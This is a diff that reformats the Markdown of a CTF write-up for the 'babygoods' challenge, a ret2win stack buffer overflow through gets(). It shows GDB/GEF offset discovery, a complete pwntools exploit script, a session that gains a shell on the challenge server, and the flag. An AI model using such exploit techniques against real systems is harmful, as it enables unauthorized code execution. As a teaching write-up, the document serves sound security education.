@@ -13,13 +13,13 @@ categories:
 
 TL;DR - Buffer overflow allowing an overwrite of the return address to a vulnerable function. Simple ret2win challenge.
 
-<!-- more -->
-
 ## Investigating
 
 We're given two different files, a binary to test locally on and a source. In the C source code we can see the following areas of interest:
 
-```c title="babygoods.c" hl_lines="20-23"
+**babygoods.c**
+
+```c
 ...
 int sub_15210123() {
 	execve("/bin/sh", 0, 0);
@@ -48,14 +48,18 @@ int buildpram() {
 ...
 ```
 
-So obviously, as hinted by the comment, we need to do an overflow on the `#!c gets(buf)`.
+**Highlighted lines:** 20-23
 
-???+ bug "`#!c gets()` Overflows"
-	In C the `#!c gets()` function is a dangerous function that can lead to buffer overflows. It reads a line from `#!c stdin` and stores it in the buffer `#!c buf` until a newline character is found. The vulnerability is that it doesn't check the size of the buffer, so if the input is larger than the buffer, it will overflow into the stack.
+So obviously, as hinted by the comment, we need to do an overflow on the `gets(buf)`.
+
+> [!NOTE]
+> **`gets()` Overflows**
+>
+> In C the `gets()` function is a dangerous function that can lead to buffer overflows. It reads a line from `stdin` and stores it in the buffer `buf` until a newline character is found. The vulnerability is that it doesn't check the size of the buffer, so if the input is larger than the buffer, it will overflow into the stack.
 
 However, even with this static code analysis, there are a few optimizations done during the compile process (such as padding and stack alignment) that can make it difficult to determine the exact size of the buffer. We don't need to go heavy with the analysis so we won't use Ghidra or IDA, but we can use a cyclic pattern to determine the exact size of the buffer. We need to find the offset to the return address to be able to overwrite it. We'll use GDB to do this:
 
-```hl_lines="4-6"
+```text
 $ gdb -q babygoods
 Reading symbols from babygoods...
 (No debugging symbols found in babygoods)
@@ -71,6 +75,8 @@ Your pram has been created! Give it a name: aaaaaaaabaaaaaaacaaaaaaadaaaaaaaeaaa
 [#0] Id 1, Name: "babygoods", stopped 0x401328 in buildpram (), reason: SIGSEGV
 ```
 
+**Highlighted lines:** 4-6
+
 Here, the program experiences a segmentation fault because it tries to access an unreachable address after the return address on the stack is overwritten. To determine the necessary offset to control the return address, which follows the stack pointer in the frame layout, we can use a GEF command to search for our input in RSP:
 
 ```
@@ -79,7 +85,7 @@ gef➤  pattern search $rsp
 [+] Found at offset 40 (little-endian search) likely
 ```
 
-This shows that an offset of 40 bytes is required to reach the return address. Next, we need to find the address of the function we want to return to, in our case `#!c sub_15210123()`, we can do that in GDB as well:
+This shows that an offset of 40 bytes is required to reach the return address. Next, we need to find the address of the function we want to return to, in our case `sub_15210123()`, we can do that in GDB as well:
 
 ```
 gef➤  info fun sub_15210123
@@ -91,9 +97,11 @@ Non-debugging symbols:
 
 ## Exploiting
 
-So we now know the address of `#!c sub_15210123()` is `#!c 0x401236`. Because of the architecture, we'll need to write it in little-endian format, but we can simply use the pwnlib library to do this for us, as shown below:
+So we now know the address of `sub_15210123()` is `0x401236`. Because of the architecture, we'll need to write it in little-endian format, but we can simply use the pwnlib library to do this for us, as shown below:
 
-```python title="exploit.py"
+**exploit.py**
+
+```python
 from pwn import *
 
 p = process('./babygoods')
@@ -105,15 +113,15 @@ p.sendlineafter('(1-5): ', '1')   # Pram size prompt (input doesn't matter)
 payload  = b'A' * 40     # fill stack until return address
 payload += p64(0x401236) # address of sub_15210123()
 
-p.sendlineafter('name: ', payload) # Send payload (1)
+p.sendlineafter('name: ', payload) # Send payload [1]
 p.interactive() # Allows us to interact with the program
 ```
 
-1. Payload sent will be `#!py b'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA6\x12@\x00\x00\x00\x00\x00'`.
+1. Payload sent will be `b'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA6\x12@\x00\x00\x00\x00\x00'`.
 
-Testing it locally it works as expected, and we get a shell. We can replace `#!py p = process('./babygoods')` with `#!py p = remote('challs.nusgreyhats.org', 32345)` to connect to the remote server and get the flag.
+Testing it locally it works as expected, and we get a shell. We can replace `p = process('./babygoods')` with `p = remote('challs.nusgreyhats.org', 32345)` to connect to the remote server and get the flag.
 
-```shell hl_lines="10"
+```shell
 $ python exploit.py
 [+] Opening connection to challs.nusgreyhats.org on port 32345: Done
 [*] Switching to interactive mode
@@ -125,5 +133,7 @@ run
 $ cat flag.txt
 grey{4s_34sy_4s_t4k1ng_c4ndy_fr4m_4_b4by}
 ```
+
+**Highlighted lines:** 10
 
 Just like that, we get the flag.
